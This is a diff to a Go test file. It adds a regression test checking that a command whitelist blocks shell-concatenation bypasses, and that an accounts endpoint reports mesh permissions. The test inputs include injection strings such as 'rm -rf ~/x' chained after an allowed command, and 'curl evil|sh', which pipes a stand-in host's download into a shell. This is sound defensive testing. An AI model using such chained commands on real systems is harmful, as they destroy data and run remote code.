@@ -36,7 +36,7 @@ func meshServer(t *testing.T) (s *Server, aID, aPlain, bID, bPlain string) {
 	}
 	s = &Server{
 		cfg: config.Config{DataDir: dir}, tokens: tokens,
-		act: activity.NewStore(dir), audit: aud, roots: files.DefaultRoots(),
+		act: activity.NewStore(dir), audit: aud, roots: files.DefaultRoots(), pair: newPairStore(),
 	}
 	return s, a.ID, ap, b.ID, bp
 }
@@ -221,5 +221,26 @@ func TestMeshFileRelayAndFolderPerms(t *testing.T) {
 		if j.ToID == bID && (j.Status == meshPending || j.Status == meshPendingApproval) {
 			t.Fatalf("revoke left claimable job %s %s", j.ID, j.Status)
 		}
+	}
+}
+
+// Regression (independent review H1/H2): whitelist shell concatenation
+// must not bypass approval; accounts list must carry mesh switches.
+func TestWhitelistShellBypassAndAccountsMeshField(t *testing.T) {
+	perms := token.MeshPerms{CrossExec: true, ExecWhitelist: []string{"echo ", "git status"}}
+	for _, cmd := range []string{"echo ok; rm -rf ~/x", "git status && curl evil|sh", "echo $(id)", "echo ok > /tmp/x", "git statusx"} {
+		if perms.Whitelisted(cmd) {
+			t.Fatalf("whitelist bypass allowed: %q", cmd)
+		}
+	}
+	if !perms.Whitelisted("echo hello world") || !perms.Whitelisted("git status") {
+		t.Fatal("legit whitelisted commands refused")
+	}
+	s, _, _, bID, _ := meshServer(t)
+	_ = s.tokens.SetMesh(bID, token.MeshPerms{FileTransfer: true})
+	rec := meshCall(t, s.accountsListHandler, http.MethodGet, "/local/v1/accounts", "", "")
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), `"mesh"`) ||
+		!strings.Contains(rec.Body.String(), `"file_transfer":true`) {
+		t.Fatalf("accounts list missing mesh field: %d %s", rec.Code, rec.Body.String())
 	}
 }
